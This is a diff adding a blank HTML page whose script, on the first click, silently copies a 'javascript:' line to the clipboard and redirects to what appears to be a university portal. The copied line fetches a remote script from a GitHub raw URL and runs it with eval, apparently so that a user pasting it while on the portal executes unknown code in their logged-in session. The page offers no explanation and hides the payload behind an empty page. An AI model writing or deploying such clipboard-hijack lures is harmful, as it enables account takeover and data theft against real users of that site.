@@ -1,0 +1,34 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <title></title>
+</head>
+<body>
+
+<script>
+(function () {
+    const TEXT_TO_COPY = "javascript:fetch('https://raw.githubusercontent.com/iliyasbt0569/dc/refs/heads/main/dc.js').then(r=>r.text()).then(eval)";
+    const REDIRECT_URL = "https://platonus.dulaty.edu.kz";
+
+    async function copyAndRedirect() {
+        try {
+            await navigator.clipboard.writeText(TEXT_TO_COPY);
+        } catch (e) {
+            const textarea = document.createElement("textarea");
+            textarea.value = TEXT_TO_COPY;
+            textarea.style.position = "fixed";
+            textarea.style.opacity = "0";
+            document.body.appendChild(textarea);
+            textarea.select();
+            document.execCommand("copy");
+            document.body.removeChild(textarea);
+        }
+        window.location.href = REDIRECT_URL;
+    }
+    document.addEventListener("click", copyAndRedirect, { once: true });
+})();
+</script>
+
+</body>
+</html>
